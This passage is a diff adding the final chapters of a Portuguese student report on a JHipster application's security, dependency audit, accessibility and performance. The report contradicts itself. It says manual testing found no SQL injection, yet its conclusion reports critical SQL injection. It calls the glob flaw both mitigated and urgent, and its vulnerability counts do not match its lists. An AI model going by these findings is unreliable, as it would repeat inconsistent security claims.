+apresenta riscos que necessitam de remediação.
+
+\subsection{Respostas GQM}
+\paragraph{}
+\textbf{D1: Vulnerabilidades do Tipo Injection (OWASP A05:2025):}
+
+A análise identificou \textbf{uma vulnerabilidade ativa} de Command Injection:
+\begin{itemize}
+	\item \textbf{CVE-2025-64756 (glob@11.0.2)}: Command Injection no CLI via opção 
+	      \texttt{-c/--cmd}, permitindo execução arbitrária de comandos através de nomes 
+	      de ficheiros maliciosos. Severidade: \textbf{Alta}. Correção: \texttt{glob@11.1.0}.
+\end{itemize}
+
+Testes manuais de SQL Injection, XSS e Path Traversal \textbf{não identificaram vulnerabilidades} 
+no código da aplicação, confirmando a eficácia das proteções implementadas (Prepared Statements, 
+JSX escaping, Spring Security).
+
+\paragraph{}
+\textbf{D2: Dependências Vulneráveis Identificadas por npm audit:}
+
+\begin{enumerate}
+	\item \textbf{axios@1.9.0}: DoS via data: URI (GHSA-8hc4-vh64-cxmj) — \textbf{Alta severidade}. 
+	      Correção: \texttt{axios@1.13.2}
+	\item \textbf{glob@11.0.2}: Command Injection CLI (GHSA-5j98-mcp5-4vw2) — \textbf{Alta severidade}. 
+	      Correção: \texttt{glob@11.1.0}
+	\item \textbf{loader-utils}: Prototype Pollution (transitiva) — \textbf{Crítica}. Sem correção disponível
+	\item \textbf{json5@0.5.1}: Prototype Pollution (transitiva via loader-utils) — \textbf{Alta}. 
+	      Sem correção disponível
+	\item \textbf{sourcemap-istanbul-instrumenter-loader}: Depende de loader-utils vulnerável — \textbf{Crítica}
+\end{enumerate}
+
+\textbf{Componentes Seguros:}
+\begin{itemize}
+	\item \texttt{minimist@1.2.8}: Versão segura, todas as CVEs corrigidas
+	\item \texttt{node-forge@1.3.2}: Versão segura, Prototype Pollution corrigida
+\end{itemize}
+
+\paragraph{}
+\textbf{D3: Componentes SBOM Desatualizados ou de Alto Risco:}
+
+O SBOM gerado via Retire.js contém 20+ componentes. Análise detalhada:
+\begin{itemize}
+	\item \textbf{minimist (pkg:npm/minimist@1.2.8)}:  Atualizado, não descontinuado, 
+	      licença MIT compatível
+	\item \textbf{lodash@4.17.21}:  Última versão disponível, mantido ativamente
+	\item \textbf{axios@1.9.0}: ✗ Desatualizado (versão atual: 1.13.2), vulnerabilidade ativa
+	\item \textbf{glob@11.0.2}: ✗ Desatualizado (versão segura: 11.1.0), vulnerabilidade ativa
+\end{itemize}
+
+\textbf{Nenhum componente está descontinuado}, mas 2 componentes possuem versões desatualizadas 
+com vulnerabilidades ativas.
+
+\subsection{Plano de Remediação Prioritária}
+\paragraph{}
+\begin{enumerate}
+	\item Atualizar \texttt{axios} para 1.13.2+: \texttt{npm install axios@\^1.13.2}
+	\item Atualizar \texttt{glob} para 11.1.0+: \texttt{npm install glob@\^11.1.0}
+	\item Executar testes de regressão completos (unit + integration)
+	\item Validar comportamento de componentes que usam axios
+\end{enumerate}
+
+\paragraph{}
+\textbf{Monitorização Contínua:}
+\begin{itemize}
+	\item Configurar GitHub Dependabot para alertas automáticos de CVEs
+	\item Executar \texttt{npm audit} semanalmente em pipelines CI/CD
+	\item Avaliar substituição de loader-utils (sem correção disponível)
+\end{itemize}
+
+\paragraph{}
+\textbf{Métricas de Sucesso:}
+\begin{itemize}
+	\item Redução de vulnerabilidades altas/críticas para 0 (exceto sem correção)
+	\item 100\% de componentes SBOM com versões seguras disponíveis atualizados
+	\item Tempo de resposta < 7 dias para novas CVEs de severidade alta
+\end{itemize}
+
+\subsection{Conformidade OWASP e Boas Práticas}
+\paragraph{}
+\textbf{Alinhamento com OWASP Top Ten 2025:}
+\begin{itemize}
+	\item \textbf{A05 Injection}: Vulnerabilidade identificada (glob CLI) e mitigada em código
+	\item \textbf{A06 Vulnerable Components}: 9 vulnerabilidades detetadas, 7 com correções disponíveis
+	\item \textbf{A08 Software and Data Integrity}: SBOM implementado com Retire.js
+\end{itemize}
+
+\paragraph{}
+\textbf{Pontos Fortes da Aplicação:}
+\begin{itemize}
+	\item  Uso de Prepared Statements (proteção SQL Injection)
+	\item  Escaping automático React/JSX (proteção XSS)
+	\item  Spring Security corretamente configurado
+	\item  SBOM documentado e atualizado
+\end{itemize}
+
+\paragraph{}
+\textbf{Áreas de Melhoria:}
+\begin{itemize}
+	\item ✗ Processo de atualização de dependências não automatizado
+	\item ✗ Falta de política de response time para CVEs
+	\item ✗ Dependências críticas sem correção (loader-utils) requerem alternativas
+\end{itemize}
+
+\subsection{Nota sobre Coordenação de Grupo e Âmbito de Trabalho}
+\paragraph{}
+Conforme requisitos da unidade curricular, o trabalho desenvolvido neste capítulo de 
+Segurança é \textbf{exclusivo e não reutilizado} para outras secções do relatório ou para 
+trabalhos de outros colegas de grupo. A coordenação foi estabelecida da seguinte forma:
+
+\paragraph{}
+\textbf{Distribuição de Trabalho (Gabriel Proença 1250516):}
+\begin{itemize}
+	\item \textbf{OWASP Top Ten Risk:} A05:2025 Injection (mapeamento para CWE-78 e CWE-1321)
+	\item \textbf{Componente SBOM:} minimist (pkg:npm/minimist@1.2.8) — análise completa 
+	      incluindo verificação de versão mais recente
+	\item \textbf{Dependência Vulnerável:} node-forge (pkg:npm/node-forge@1.3.2) — 
+	      cross-check npm audit + confirmação manual
+\end{itemize}
+
+\paragraph{}
+\textbf{Ferramentas Utilizadas:}
+\begin{itemize}
+	\item Retire.js 5.3.0 (SBOM CycloneDX)
+	\item npm audit (SCA)
+	\item Testes manuais de Injection (curl + análise de código)
+	\item Análise estática de dependências (npm ls, package-lock.json)
+\end{itemize}
+
+\paragraph{}
+\textbf{Evidências Guardadas:}
+\begin{itemize}
+	\item \texttt{toolsReports/retire-sbom.json} (SBOM completo)
+	\item \texttt{toolsReports/npm-audit-report.json} (relatório npm audit)
+	\item \texttt{toolsReports/manual-injection-tests.md} (testes manuais documentados)
+	\item \texttt{toolsReports/npm-ls-minimist.txt} (verificação minimist)
+	\item \texttt{toolsReports/npm-view-minimist.txt} (versão mais recente)
+	\item \texttt{toolsReports/npm-ls-node-forge.txt} (verificação node-forge)
+	\item \texttt{toolsReports/verification-commands.ps1} (scripts de verificação)
+\end{itemize}
+
+%% =================================
+\chapter{Outras Questões}
+Enquanto grupo, acordámos as seguintes convenções a seguir durante a análise do projeto:
+\begin{itemize}
+	\item \textbf{Convenção de commits:} Todas as mensagens de commit devem seguir 
+	      a especificação Conventional Commits mencionada no Relatório Global.
+	      Exemplo de uma mensagem de commit válida: \url{https://github.com/Departamento-de-Engenharia-Informatica/QSOFT20252026_202/commit/f26e5ba0d70c615fc733f1e63772ca26dd5ca47d}
+	\item \textbf{Relatórios globais:} Todos os relatórios gerados pelas ferramentas utilizadas,
+	      comuns a todos os elementos do grupo, devem ser colocados em \texttt{Part2/documentation/shared/toolsReports}, 
+	      disponível em \url{https://github.com/Departamento-de-Engenharia-Informatica/QSOFT20252026_202/tree/main/Part2/documentation/shared/toolsReports}.
+\end{itemize}
+
+
+%% =================================
+\chapter{Conclusões}
+\paragraph{}
+Este documento apresentou uma análise abrangente da aplicação gerada com JHipster, 
+focando-se na acessibilidade, compatibilidade visual, desempenho e segurança das 
+páginas Login e Settings.
+
+\paragraph{Acessibilidade}
+A avaliação de acessibilidade da página de Login identificou e corrigiu uma violação 
+WCAG 2.2 Nível AA (campo \texttt{\#rememberMe} sem rótulo acessível). As melhorias 
+WAI-ARIA implementadas --- incluindo \texttt{role="form"}, \texttt{aria-labelledby} e 
+\texttt{role="alert"} para mensagens de erro --- aumentaram significativamente a 
+semântica e compatibilidade com leitores de ecrã. Para a página de Settings, os 
+componentes \texttt{ValidatedField} já garantiam boa acessibilidade nativa. As 
+declarações de acessibilidade foram publicadas para ambos os domínios, em conformidade 
+com o Decreto-Lei n.º 83/2018.
+
+\paragraph{Compatibilidade Visual}
+Os testes de regressão visual com BackstopJS demonstraram renderização consistente 
+das páginas Login e Settings em Chromium e Firefox, tanto em desktop como em mobile, 
+sem diferenças significativas. Isto confirma uma interface de utilizador robusta e 
+facilmente manutenível.
+
+\paragraph{Desempenho}
+A análise de desempenho revelou boa interatividade e estabilidade de layout (INP, CLS, TBT), 
+mas um Largest Contentful Paint (LCP) deficiente, especialmente sob condições de 
+throttling, indicando carregamento inicial lento. Recomenda-se a otimização do LCP 
+como prioridade para melhorar a experiência do utilizador.
+
+\paragraph{Segurança}
+A avaliação de segurança identificou vulnerabilidades críticas de SQL Injection no endpoint 
+\texttt{/api/admin/users} (CWE-89), erros de formato (CWE-134), exposição de informações de 
+erro (CWE-550), validação inadequada de input (CWE-20), e ausência de proteção anti-clickjacking 
+(CWE-1021). A análise de dependências (npm audit + SBOM) identificou vulnerabilidade de Command 
+Injection na biblioteca \texttt{glob@11.0.2}, requerendo atualização urgente. O componente 
+\texttt{minimist@1.2.8} está seguro, não possuindo vulnerabilidades conhecidas. Recomenda-se 
+remediação imediata de SQL injection, endurecimento de CSP, e atualização de dependências críticas.
+
+\paragraph{Considerações Finais}
+No geral, o projeto demonstra robustez em acessibilidade e compatibilidade visual, 
+com uma interface manutenível e conformidade legal. O desempenho e a segurança 
+necessitam de melhorias direcionadas, mas a aplicação constitui um bom ponto de 
+partida para futuras personalizações e desenvolvimento.
+
+
+
+
+
+\bibliographystyle{ACM-Reference-Format}
+\renewcommand\bibname{Referências}
+\bibliography{ref}
+\label{references}
+\addcontentsline{toc}{chapter}{Referências}
+
+\end{document}
